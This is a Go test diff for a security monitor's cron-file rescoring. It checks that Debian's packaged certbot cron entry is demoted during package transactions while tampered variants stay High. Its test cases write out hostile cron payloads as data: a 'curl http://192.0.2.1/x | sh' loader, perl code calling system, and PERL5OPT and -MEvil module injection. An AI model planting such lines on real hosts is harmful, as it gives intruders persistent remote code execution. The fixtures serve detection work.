@@ -4,6 +4,7 @@ import (
 	"context"
 	"os"
 	"path/filepath"
+	"strings"
 	"testing"
 	"time"
 
@@ -287,5 +288,64 @@ func TestCheckSensitiveFilesDemotesNewCronInPkgWindow(t *testing.T) {
 	}
 	if got[0].Severity != alert.Warning {
 		t.Fatalf("benign cron in pkg window must demote to Warning, got %v", got[0].Severity)
+	}
+}
+
+// certbotCron is /etc/cron.d/certbot as Debian 12 and 13 and Ubuntu 24.04 and
+// 26.04 ship it, with the comments shortened.
+const certbotCron = `# /etc/cron.d/certbot: crontab entries for the certbot package
+SHELL=/bin/sh
+PATH=/usr/local/sbin:/usr/local/bin:/sbin:/bin:/usr/sbin:/usr/bin
+
+0 */12 * * * root test -x /usr/bin/certbot -a \! -d /run/systemd/system && perl -e 'sleep int(rand(43200))' && certbot -q renew --no-random-sleep-on-renew
+`
+
+// A package's random delay runs no code of its own. Anything else given to
+// perl, or added next to the delay, still keeps the change High.
+func TestRescoreSensitiveRandomDelay(t *testing.T) {
+	const delay = `perl -e 'sleep int(rand(43200))'`
+	change := func(from, to string) string {
+		t.Helper()
+		if strings.Count(certbotCron, from) != 1 {
+			t.Fatalf("%q is not in the packaged file once", from)
+		}
+		return strings.Replace(certbotCron, from, to, 1)
+	}
+	for _, tc := range []struct {
+		name, content string
+		inTransaction alert.Severity
+	}{
+		{"packaged", certbotCron, alert.Warning},
+		{"Ubuntu 22.04", change(" --no-random-sleep-on-renew", ""), alert.Warning},
+		{"other perl code", change(delay, `perl -e 'system("id")'`), alert.High},
+		{"code after the delay", change(delay, `perl -e 'sleep int(rand(43200)); system("id")'`), alert.High},
+		{"code as the delay", change("43200", `system("id")`), alert.High},
+		{"second perl script", change(delay, delay+` -e 'system("id")'`), alert.High},
+		{"second perl script with features", change(delay, delay+` -E 'system("id")'`), alert.High},
+		{"module", change(delay, delay+` -MEvil`), alert.High},
+		{"joined quoting", change(delay, delay+`";system(id)"`), alert.High},
+		{"environment", change(delay, `PERL5OPT=-MEvil `+delay), alert.High},
+		{"piped delay", change(delay+" &&", delay+" |"), alert.High},
+		{"loader instead of the command", change("certbot -q renew", "curl http://192.0.2.1/x | sh"), alert.High},
+		{"loader on a new line", certbotCron + "* * * * * root /tmp/x.sh\n", alert.High},
+		{"perl on a new line", certbotCron + "* * * * * root perl -e 'system(\"id\")'\n", alert.High},
+	} {
+		t.Run(tc.name, func(t *testing.T) {
+			log := filepath.Join(t.TempDir(), "dpkg.log")
+			if err := os.WriteFile(log, nil, 0o600); err != nil {
+				t.Fatal(err)
+			}
+			old := pkgManagerLogs
+			t.Cleanup(func() { pkgManagerLogs = old })
+			in := alert.Finding{Severity: alert.High}
+			pkgManagerLogs = []string{log}
+			if got := rescoreSensitive(in, "cron", []byte(tc.content), 0, false, time.Now()).Severity; got != tc.inTransaction {
+				t.Errorf("during a package transaction: %v, want %v", got, tc.inTransaction)
+			}
+			pkgManagerLogs = nil
+			if got := rescoreSensitive(in, "cron", []byte(tc.content), 0, false, time.Now()).Severity; got != alert.High {
+				t.Errorf("without a package transaction: %v, want High", got)
+			}
+		})
 	}
 }
